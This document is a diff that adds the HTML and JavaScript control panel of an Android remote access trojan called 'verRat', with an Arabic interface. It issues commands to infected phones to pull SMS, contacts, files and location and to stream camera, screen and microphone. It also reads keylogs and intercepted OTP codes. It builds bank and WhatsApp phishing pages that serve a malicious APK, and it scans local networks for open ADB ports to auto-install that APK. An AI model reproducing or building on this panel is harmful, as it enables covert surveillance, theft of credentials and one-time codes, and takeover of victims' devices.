@@ -1,0 +1,536 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>verRat — لوحة التحكم</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:'Cairo',sans-serif}
+html,body{width:100%;height:100%;background:#050505;color:#fff;overflow:hidden}
+
+.layout{display:flex;height:100vh}
+
+/* Sidebar */
+.sidebar{
+  width:220px;min-width:220px;background:#0a0a0a;border-left:1px solid #1a1a1a;
+  display:flex;flex-direction:column;z-index:10;
+}
+.sidebar .logo{padding:24px 20px;border-bottom:1px solid #1a1a1a;display:flex;align-items:center;gap:10px}
+.sidebar .logo img{width:38px}
+.sidebar .logo span{font-size:20px;font-weight:900;color:#ff0022;letter-spacing:1px}
+.sidebar .logo sub{font-size:11px;color:#444;display:block;margin-top:2px}
+.nav-item{
+  display:flex;align-items:center;gap:12px;padding:14px 20px;
+  color:#666;cursor:pointer;transition:all .2s;font-size:14px;
+  border-right:3px solid transparent;
+}
+.nav-item:hover,.nav-item.active{color:#fff;background:#111;border-right-color:#ff0022}
+.nav-item .icon{font-size:18px;min-width:24px;text-align:center}
+.sidebar .bottom{margin-top:auto;padding:16px 20px;border-top:1px solid #1a1a1a}
+.sidebar .bottom a{color:#444;font-size:13px;text-decoration:none;display:block;padding:6px 0}
+.sidebar .bottom a:hover{color:#ff0022}
+
+/* Stats bar */
+.stats-bar{
+  display:flex;gap:16px;padding:14px 24px;background:#0a0a0a;
+  border-bottom:1px solid #1a1a1a;
+}
+.stat{
+  background:#111;border:1px solid #1e1e1e;border-radius:10px;
+  padding:10px 20px;min-width:120px;
+}
+.stat .val{font-size:26px;font-weight:900;color:#ff0022}
+.stat .lbl{font-size:12px;color:#555;margin-top:2px}
+
+/* Main area */
+.main{flex:1;display:flex;flex-direction:column;overflow:hidden}
+.content{flex:1;overflow:hidden;position:relative}
+
+/* Tabs */
+.tab-bar{display:flex;gap:4px;padding:14px 24px 0;background:#070707;border-bottom:1px solid #111}
+.tab{
+  padding:8px 20px;border-radius:8px 8px 0 0;font-size:14px;cursor:pointer;
+  color:#555;border:1px solid transparent;border-bottom:none;
+  transition:all .2s;
+}
+.tab:hover{color:#ccc}
+.tab.active{color:#ff0022;background:#0a0a0a;border-color:#1a1a1a}
+
+/* Panels */
+.panel{display:none;height:100%;overflow:auto;padding:24px}
+.panel.active{display:block}
+
+/* Map */
+#map-panel{display:none;height:100%;position:relative}
+#map-panel.active{display:block}
+#map{height:100%;width:100%}
+
+/* Device table */
+table{width:100%;border-collapse:collapse;font-size:13px}
+th{padding:10px 14px;text-align:right;color:#555;font-weight:600;border-bottom:1px solid #1a1a1a}
+td{padding:10px 14px;border-bottom:1px solid #111;color:#ccc}
+tr:hover td{background:#0d0d0d}
+.badge{display:inline-block;padding:3px 10px;border-radius:50px;font-size:11px;font-weight:700}
+.badge.online{background:#00ff4420;color:#00ff44}
+.badge.offline{background:#ff002215;color:#ff4444}
+.badge.rooted{background:#ff880020;color:#ff8800}
+
+/* Control panel */
+.cmd-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(160px,1fr));gap:12px;margin-bottom:24px}
+.cmd-btn{
+  background:#111;border:1px solid #1e1e1e;border-radius:10px;
+  padding:16px;cursor:pointer;transition:all .2s;text-align:center;
+  color:#ccc;font-size:13px;font-family:'Cairo',sans-serif;
+}
+.cmd-btn:hover{border-color:#ff0022;color:#ff0022;background:#0d0d0d}
+.cmd-btn .cmd-icon{font-size:28px;display:block;margin-bottom:6px}
+
+.select-bot{
+  background:#111;border:1px solid #222;border-radius:8px;
+  padding:10px 16px;color:#fff;font-size:14px;margin-bottom:20px;
+  font-family:'Cairo',sans-serif;width:300px;
+}
+
+/* Camera / screen */
+.stream-box{
+  background:#0a0a0a;border:1px solid #1a1a1a;border-radius:12px;
+  overflow:hidden;position:relative;
+}
+.stream-box img,.stream-box canvas{
+  width:100%;display:block;
+}
+.stream-label{position:absolute;top:10px;right:10px;background:#ff002299;border-radius:6px;padding:4px 10px;font-size:12px}
+
+/* Phishing */
+.ph-card{background:#111;border:1px solid #1e1e1e;border-radius:12px;padding:20px;margin-bottom:12px;display:flex;align-items:center;justify-content:space-between}
+.ph-actions{display:flex;gap:8px}
+.btn-sm{padding:6px 14px;border-radius:6px;border:1px solid #333;background:transparent;color:#aaa;cursor:pointer;font-size:12px;font-family:'Cairo',sans-serif;transition:all .2s}
+.btn-sm:hover{border-color:#ff0022;color:#ff0022}
+.btn-sm.danger:hover{border-color:#ff0022;background:#ff002215;color:#ff4444}
+
+/* LAN scanner */
+.scan-result{background:#111;border:1px solid #1e1e1e;border-radius:8px;padding:12px 16px;margin-bottom:8px;display:flex;align-items:center;justify-content:space-between}
+.ip-badge{font-family:monospace;color:#00ff44;font-size:14px}
+
+/* Keylog / notif */
+.log-entry{background:#0d0d0d;border:1px solid #111;border-radius:8px;padding:10px 14px;margin-bottom:6px;font-size:13px}
+.log-entry .meta{color:#555;font-size:11px;margin-bottom:4px}
+.otp-badge{background:#ff880020;color:#ff8800;padding:2px 8px;border-radius:50px;font-size:11px;font-weight:700;margin-right:6px}
+</style>
+</head>
+<body>
+<div class="layout">
+  <!-- Sidebar -->
+  <nav class="sidebar">
+    <div class="logo">
+      <img src="/static/logo.png" onerror="this.style.display='none'">
+      <div><span>verRat</span><sub>C2 Panel</sub></div>
+    </div>
+    <div class="nav-item active" onclick="showTab('map')"><span class="icon">🌐</span> الخريطة</div>
+    <div class="nav-item" onclick="showTab('devices')"><span class="icon">📱</span> الأجهزة</div>
+    <div class="nav-item" onclick="showTab('control')"><span class="icon">🎮</span> التحكم</div>
+    <div class="nav-item" onclick="showTab('camera')"><span class="icon">📷</span> الكاميرا</div>
+    <div class="nav-item" onclick="showTab('phishing')"><span class="icon">🎣</span> التصيد</div>
+    <div class="nav-item" onclick="showTab('lan')"><span class="icon">📡</span> LAN / ADB</div>
+    <div class="nav-item" onclick="showTab('keylogs')"><span class="icon">⌨️</span> Keylogger</div>
+    <div class="nav-item" onclick="showTab('notifs')"><span class="icon">🔔</span> الإشعارات</div>
+    <div class="nav-item" onclick="showTab('files')"><span class="icon">📁</span> الملفات</div>
+    <div class="sidebar bottom">
+      <a href="/logout">🚪 تسجيل الخروج</a>
+    </div>
+  </nav>
+
+  <!-- Main -->
+  <div class="main">
+    <!-- Stats -->
+    <div class="stats-bar">
+      <div class="stat"><div class="val" id="stat-online">0</div><div class="lbl">متصل الآن</div></div>
+      <div class="stat"><div class="val" id="stat-total">{{ devices|length }}</div><div class="lbl">إجمالي الأجهزة</div></div>
+      <div class="stat"><div class="val" id="stat-rooted">{{ devices|selectattr('is_rooted')|list|length }}</div><div class="lbl">مروّت</div></div>
+      <div class="stat"><div class="val" id="stat-otp">0</div><div class="lbl">OTP اليوم</div></div>
+    </div>
+
+    <!-- Tab bar -->
+    <div class="tab-bar">
+      <div class="tab active" onclick="showTab('map')" data-tab="map">🌐 الخريطة</div>
+      <div class="tab" onclick="showTab('devices')" data-tab="devices">📱 الأجهزة</div>
+      <div class="tab" onclick="showTab('control')" data-tab="control">🎮 تحكم</div>
+      <div class="tab" onclick="showTab('camera')" data-tab="camera">📷 بث</div>
+      <div class="tab" onclick="showTab('phishing')" data-tab="phishing">🎣 تصيد</div>
+      <div class="tab" onclick="showTab('lan')" data-tab="lan">📡 LAN</div>
+      <div class="tab" onclick="showTab('keylogs')" data-tab="keylogs">⌨️ Keylog</div>
+      <div class="tab" onclick="showTab('notifs')" data-tab="notifs">🔔 OTP</div>
+      <div class="tab" onclick="showTab('files')" data-tab="files">📁 ملفات</div>
+    </div>
+
+    <div class="content">
+      <!-- Map -->
+      <div id="tab-map" class="panel active" style="padding:0;height:100%">
+        <div id="map" style="height:100%"></div>
+      </div>
+
+      <!-- Devices -->
+      <div id="tab-devices" class="panel">
+        <table>
+          <thead><tr><th>الجهاز</th><th>IP</th><th>الإصدار</th><th>البطارية</th><th>الحالة</th><th>Root</th><th>آخر ظهور</th></tr></thead>
+          <tbody id="dev-table">
+            {% for d in devices %}
+            <tr>
+              <td>{{ d.manufacturer }} {{ d.model }}</td>
+              <td style="font-family:monospace">{{ d.ip }}</td>
+              <td>Android {{ d.version }}</td>
+              <td>{{ d.battery }}%</td>
+              <td><span class="badge {{ 'online' if d.is_online else 'offline' }}">{{ 'متصل' if d.is_online else 'غير متصل' }}</span></td>
+              <td>{% if d.is_rooted %}<span class="badge rooted">ROOT</span>{% else %}—{% endif %}</td>
+              <td>{{ d.last_seen }}</td>
+            </tr>
+            {% endfor %}
+          </tbody>
+        </table>
+      </div>
+
+      <!-- Control -->
+      <div id="tab-control" class="panel">
+        <select class="select-bot" id="sel-bot">
+          <option value="">— اختر جهاز —</option>
+          {% for d in devices %}
+          <option value="{{ d.bot_id }}">{{ d.manufacturer }} {{ d.model }} ({{ d.ip }})</option>
+          {% endfor %}
+        </select>
+        <div class="cmd-grid">
+          <div class="cmd-btn" onclick="cmd('get_sms')"><span class="cmd-icon">💬</span>سحب SMS</div>
+          <div class="cmd-btn" onclick="cmd('get_contacts')"><span class="cmd-icon">👤</span>جهات الاتصال</div>
+          <div class="cmd-btn" onclick="cmd('get_calls')"><span class="cmd-icon">📞</span>سجل المكالمات</div>
+          <div class="cmd-btn" onclick="cmd('get_location')"><span class="cmd-icon">📍</span>الموقع</div>
+          <div class="cmd-btn" onclick="cmd('camera_start')"><span class="cmd-icon">📷</span>بث الكاميرا</div>
+          <div class="cmd-btn" onclick="cmd('camera_stop')"><span class="cmd-icon">🚫</span>إيقاف الكاميرا</div>
+          <div class="cmd-btn" onclick="cmd('screen_start')"><span class="cmd-icon">🖥️</span>بث الشاشة</div>
+          <div class="cmd-btn" onclick="cmd('mic_start')"><span class="cmd-icon">🎙️</span>تسجيل الميك</div>
+          <div class="cmd-btn" onclick="cmd('list_files',{path:'/sdcard'})"><span class="cmd-icon">📁</span>قائمة الملفات</div>
+          <div class="cmd-btn" onclick="sendSmsModal()"><span class="cmd-icon">📤</span>إرسال SMS</div>
+          <div class="cmd-btn" onclick="cmd('vibrate')"><span class="cmd-icon">📳</span>اهتزاز</div>
+          <div class="cmd-btn" onclick="cmd('ping')"><span class="cmd-icon">📶</span>Ping</div>
+        </div>
+        <div id="cmd-output" style="background:#0a0a0a;border:1px solid #111;border-radius:10px;padding:16px;min-height:120px;font-family:monospace;font-size:13px;color:#aaa">— المخرجات ستظهر هنا —</div>
+      </div>
+
+      <!-- Camera / Screen stream -->
+      <div id="tab-camera" class="panel">
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:16px">
+          <div class="stream-box">
+            <span class="stream-label">📷 الكاميرا</span>
+            <img id="cam-img" src="data:image/gif;base64,R0lGODlhAQABAAAAACH5BAEKAAEALAAAAAABAAEAAAICTAEAOw==" style="background:#111;min-height:280px">
+          </div>
+          <div class="stream-box">
+            <span class="stream-label">🖥️ الشاشة</span>
+            <img id="scr-img" src="data:image/gif;base64,R0lGODlhAQABAAAAACH5BAEKAAEALAAAAAABAAEAAAICTAEAOw==" style="background:#111;min-height:280px">
+          </div>
+        </div>
+      </div>
+
+      <!-- Phishing -->
+      <div id="tab-phishing" class="panel">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:20px">
+          <h2 style="color:#ff0022">🎣 صفحات التصيد</h2>
+          <button class="btn-sm" onclick="createPhishing()">+ إنشاء صفحة جديدة</button>
+        </div>
+        <div id="ph-list">جارٍ التحميل...</div>
+        <div style="margin-top:24px">
+          <h3 style="color:#888;margin-bottom:12px;font-size:14px">رفع APK</h3>
+          <input type="file" id="apk-file" accept=".apk" style="color:#aaa">
+          <button class="btn-sm" onclick="uploadApk()" style="margin-right:12px">رفع</button>
+          <span id="apk-url" style="color:#555;font-size:13px"></span>
+        </div>
+      </div>
+
+      <!-- LAN/ADB -->
+      <div id="tab-lan" class="panel">
+        <h2 style="color:#ff0022;margin-bottom:20px">📡 مسح LAN / ADB</h2>
+        <div style="display:flex;gap:12px;margin-bottom:20px;align-items:center">
+          <input id="cidr-input" class="select-bot" placeholder="192.168.1.0/24" style="width:220px;margin:0">
+          <button class="btn-sm" onclick="scanLan()">مسح</button>
+          <span id="scan-status" style="color:#555;font-size:13px"></span>
+        </div>
+        <div id="lan-results"></div>
+      </div>
+
+      <!-- Keylogs -->
+      <div id="tab-keylogs" class="panel">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:20px">
+          <h2 style="color:#ff0022">⌨️ Keylogger</h2>
+          <select class="select-bot" id="klog-bot" onchange="loadKeylogs()" style="margin:0"><option value="">— اختر جهاز —</option>{% for d in devices %}<option value="{{ d.bot_id }}">{{ d.model }}</option>{% endfor %}</select>
+        </div>
+        <div id="klog-list"></div>
+      </div>
+
+      <!-- Notifications / OTP -->
+      <div id="tab-notifs" class="panel">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:20px">
+          <h2 style="color:#ff0022">🔔 الإشعارات & OTP</h2>
+          <select class="select-bot" id="notif-bot" onchange="loadNotifs()" style="margin:0"><option value="">— اختر جهاز —</option>{% for d in devices %}<option value="{{ d.bot_id }}">{{ d.model }}</option>{% endfor %}</select>
+        </div>
+        <div id="notif-list"></div>
+      </div>
+
+      <!-- Files -->
+      <div id="tab-files" class="panel">
+        <h2 style="color:#ff0022;margin-bottom:16px">📁 مدير الملفات</h2>
+        <div style="display:flex;gap:12px;margin-bottom:16px">
+          <select class="select-bot" id="files-bot" style="margin:0;width:220px"><option value="">— اختر جهاز —</option>{% for d in devices %}<option value="{{ d.bot_id }}">{{ d.model }}</option>{% endfor %}</select>
+          <input id="files-path" class="select-bot" value="/sdcard" style="margin:0;width:220px">
+          <button class="btn-sm" onclick="browseFiles()">تصفح</button>
+        </div>
+        <div id="files-list"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+<script>
+// ── Map ──────────────────────────────────────────────────────────────────
+const map = L.map('map',{zoomControl:false}).setView([20,30],2);
+L.tileLayer('https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png',{
+  attribution:'&copy; CartoDB',maxZoom:19
+}).addTo(map);
+const markers = {};
+
+function addMarker(bot_id,lat,lng,label){
+  if(markers[bot_id]) map.removeLayer(markers[bot_id]);
+  const ico = L.divIcon({className:'',html:`<div style="width:14px;height:14px;background:#ff0022;border-radius:50%;box-shadow:0 0 10px #ff0022,0 0 20px #ff002260;border:2px solid #fff"></div>`});
+  markers[bot_id] = L.marker([lat,lng],{icon:ico}).addTo(map).bindPopup(`<b>${label}</b><br>Bot: ${bot_id}`);
+}
+{% for d in devices %}
+{% if d.lat and d.lng %}
+addMarker('{{ d.bot_id }}',{{ d.lat }},{{ d.lng }},'{{ d.manufacturer }} {{ d.model }}');
+{% endif %}
+{% endfor %}
+
+// ── WebSocket panel ───────────────────────────────────────────────────────
+const ws = new WebSocket(`ws://${location.host}/ws/panel`);
+ws.onmessage = e => {
+  const d = JSON.parse(e.data);
+  if(d.event==='device_online'||d.event==='device_info'){
+    updateStats();
+    if(d.lat&&d.lng) addMarker(d.bot_id,d.lat,d.lng,d.model||d.bot_id);
+  }
+  if(d.event==='location'&&d.lat&&d.lng){
+    addMarker(d.bot_id,d.lat,d.lng,d.bot_id);
+  }
+  if(d.event==='camera_frame'&&d.frame){
+    document.getElementById('cam-img').src='data:image/jpeg;base64,'+d.frame;
+  }
+  if(d.event==='screen_frame'&&d.frame){
+    document.getElementById('scr-img').src='data:image/jpeg;base64,'+d.frame;
+  }
+  if(d.event==='notification'&&d.otp){
+    let n=parseInt(document.getElementById('stat-otp').textContent)||0;
+    document.getElementById('stat-otp').textContent=n+1;
+  }
+  if(d.event==='file_list') renderFileList(d.path,d.data);
+};
+
+async function updateStats(){
+  const r = await fetch('/api/bots');
+  const bots = await r.json();
+  const online = bots.filter(b=>b.is_online).length;
+  document.getElementById('stat-online').textContent=online;
+  document.getElementById('stat-total').textContent=bots.length;
+  // repopulate selects
+  ['sel-bot','klog-bot','notif-bot','files-bot'].forEach(id=>{
+    const sel=document.getElementById(id);
+    const cur=sel.value;
+    while(sel.options.length>1)sel.remove(1);
+    bots.forEach(b=>{
+      const o=new Option(`${b.model} (${(b.bot_id||'').substring(0,12)}...)`,b.bot_id);
+      sel.add(o);
+    });
+    sel.value=cur;
+  });
+}
+
+// ── Tabs ─────────────────────────────────────────────────────────────────
+function showTab(name){
+  document.querySelectorAll('.panel').forEach(p=>p.classList.remove('active'));
+  document.querySelectorAll('.tab,.nav-item').forEach(t=>t.classList.remove('active'));
+  document.getElementById('tab-'+name).classList.add('active');
+  document.querySelectorAll(`[onclick*="'${name}'"]`).forEach(el=>el.classList.add('active'));
+  if(name==='map') setTimeout(()=>map.invalidateSize(),100);
+  if(name==='phishing') loadPhishing();
+}
+
+// ── Commands ──────────────────────────────────────────────────────────────
+async function cmd(type,extra={}){
+  const bot_id = document.getElementById('sel-bot').value;
+  if(!bot_id){alert('اختر جهاز أولاً');return;}
+  const r = await fetch(`/api/bot/${bot_id}/command`,{
+    method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({type,...extra})
+  });
+  const j = await r.json();
+  document.getElementById('cmd-output').textContent = JSON.stringify(j,null,2);
+}
+
+function sendSmsModal(){
+  const num = prompt('رقم الهاتف:');
+  const txt = prompt('نص الرسالة:');
+  if(num&&txt) cmd('send_sms',{number:num,text:txt});
+}
+
+// ── Phishing ──────────────────────────────────────────────────────────────
+async function loadPhishing(){
+  const r = await fetch('/api/phishing');
+  const pages = await r.json();
+  const el = document.getElementById('ph-list');
+  if(!pages.length){el.innerHTML='<p style="color:#555">لا توجد صفحات بعد</p>';return;}
+  el.innerHTML = pages.map(p=>`
+    <div class="ph-card">
+      <div>
+        <div style="font-weight:700;color:#fff;margin-bottom:4px">${p.title}</div>
+        <div style="font-size:12px;color:#555">${p.template} · ${p.visits} زيارة · ${p.downloads} تحميل</div>
+        <div style="font-size:12px;color:#ff0022;margin-top:4px;font-family:monospace">/ph/${p.slug}</div>
+      </div>
+      <div class="ph-actions">
+        <button class="btn-sm" onclick="window.open('/ph/${p.slug}')">معاينة</button>
+        <button class="btn-sm" onclick="copyLink('/ph/${p.slug}')">نسخ الرابط</button>
+      </div>
+    </div>
+  `).join('');
+}
+
+function copyLink(url){
+  navigator.clipboard.writeText(location.origin+url);
+  alert('تم نسخ الرابط ✓');
+}
+
+async function createPhishing(){
+  const templates = ['whatsapp','googleplay','gift','bank','update'];
+  const names = {whatsapp:'واتساب',googleplay:'جوجل بلاي',gift:'جائزة',bank:'بنك',update:'تحديث نظام'};
+  let opts = templates.map((t,i)=>`${i+1}. ${names[t]}`).join('\n');
+  const idx = parseInt(prompt('اختر القالب:\n'+opts))-1;
+  if(isNaN(idx)||idx<0||idx>=templates.length)return;
+  const title = prompt('عنوان الصفحة:','صفحة تصيد');
+  const apk_url = document.getElementById('apk-url').textContent || '/uploads/verrat.apk';
+  const r = await fetch('/api/phishing',{
+    method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({template:templates[idx],title,apk_url})
+  });
+  const j = await r.json();
+  alert('تم الإنشاء! الرابط:\n'+location.origin+j.url);
+  loadPhishing();
+}
+
+async function uploadApk(){
+  const f = document.getElementById('apk-file').files[0];
+  if(!f)return;
+  const fd = new FormData();
+  fd.append('file',f);
+  const r = await fetch('/api/upload_apk',{method:'POST',body:fd});
+  const j = await r.json();
+  document.getElementById('apk-url').textContent = location.origin+j.url;
+  alert('تم الرفع ✓ ' + location.origin+j.url);
+}
+
+// ── LAN/ADB ───────────────────────────────────────────────────────────────
+async function scanLan(){
+  const cidr = document.getElementById('cidr-input').value||'192.168.1.0/24';
+  document.getElementById('scan-status').textContent = 'جارٍ المسح...';
+  document.getElementById('lan-results').innerHTML = '';
+  const r = await fetch('/api/scan_lan',{
+    method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({cidr})
+  });
+  const j = await r.json();
+  document.getElementById('scan-status').textContent = `تم — ${(j.found||[]).length} جهاز`;
+  if(!j.found||!j.found.length){
+    document.getElementById('lan-results').innerHTML='<p style="color:#555">لم يُعثر على أجهزة ADB مفتوحة</p>';
+    return;
+  }
+  document.getElementById('lan-results').innerHTML = j.found.map(d=>`
+    <div class="scan-result">
+      <span class="ip-badge">${d.ip}:5555</span>
+      <div class="ph-actions">
+        <button class="btn-sm" onclick="adbInstall('${d.ip}')">Auto-Install APK</button>
+      </div>
+    </div>
+  `).join('');
+}
+
+async function adbInstall(ip){
+  if(!confirm(`تثبيت APK على ${ip}?`))return;
+  const r = await fetch('/api/adb_install',{
+    method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({ip,apk:'/app/uploads/verrat.apk'})
+  });
+  const j = await r.json();
+  alert(JSON.stringify(j,null,2));
+}
+
+// ── Keylogs ────────────────────────────────────────────────────────────────
+async function loadKeylogs(){
+  const bot_id = document.getElementById('klog-bot').value;
+  if(!bot_id)return;
+  const r = await fetch(`/api/bot/${bot_id}/data?dtype=keylogs`);
+  const rows = await r.json();
+  document.getElementById('klog-list').innerHTML = rows.length
+    ? rows.map(k=>`<div class="log-entry"><div class="meta">${k.app} · ${k.time}</div>${escHtml(k.text)}</div>`).join('')
+    : '<p style="color:#555">لا توجد بيانات</p>';
+}
+
+// ── Notifications ─────────────────────────────────────────────────────────
+async function loadNotifs(){
+  const bot_id = document.getElementById('notif-bot').value;
+  if(!bot_id)return;
+  const r = await fetch(`/api/bot/${bot_id}/data?dtype=notifications`);
+  const rows = await r.json();
+  document.getElementById('notif-list').innerHTML = rows.length
+    ? rows.map(n=>`<div class="log-entry"><div class="meta">${n.app} · ${n.time}</div><b>${escHtml(n.title)}</b> ${n.is_otp?`<span class="otp-badge">OTP: ${n.otp}</span>`:''}<br><span style="color:#aaa">${escHtml(n.body)}</span></div>`).join('')
+    : '<p style="color:#555">لا توجد إشعارات</p>';
+}
+
+// ── Files ─────────────────────────────────────────────────────────────────
+async function browseFiles(){
+  const bot_id = document.getElementById('files-bot').value;
+  const path   = document.getElementById('files-path').value;
+  if(!bot_id)return;
+  await fetch(`/api/bot/${bot_id}/command`,{
+    method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({type:'list_files',payload:{path}})
+  });
+}
+
+function renderFileList(path,data){
+  if(!Array.isArray(data))return;
+  const bot_id = document.getElementById('files-bot').value;
+  document.getElementById('files-list').innerHTML = data.map(f=>`
+    <div class="scan-result">
+      <span>${f.isDir?'📁':'📄'} ${escHtml(f.name)} <span style="color:#555;font-size:12px">${f.isDir?'':formatBytes(f.size)}</span></span>
+      ${!f.isDir?`<button class="btn-sm" onclick="pullFile('${bot_id}','${path}/${f.name}')">تحميل</button>`:''}
+    </div>
+  `).join('');
+}
+
+async function pullFile(bot_id,path){
+  await fetch(`/api/bot/${bot_id}/command`,{
+    method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({type:'pull_file',payload:{path}})
+  });
+  setTimeout(()=>{
+    ws.onmessage = e=>{
+      const d=JSON.parse(e.data);
+      if(d.event==='file_ready'){
+        const a=document.createElement('a');
+        a.href=d.url;a.download=d.name;a.click();
+      }
+    };
+  },300);
+}
+
+function escHtml(s){return String(s||'').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;')}
+function formatBytes(b){if(b<1024)return b+'B';if(b<1048576)return(b/1024).toFixed(1)+'KB';return(b/1048576).toFixed(1)+'MB';}
+</script>
+</body>
+</html>
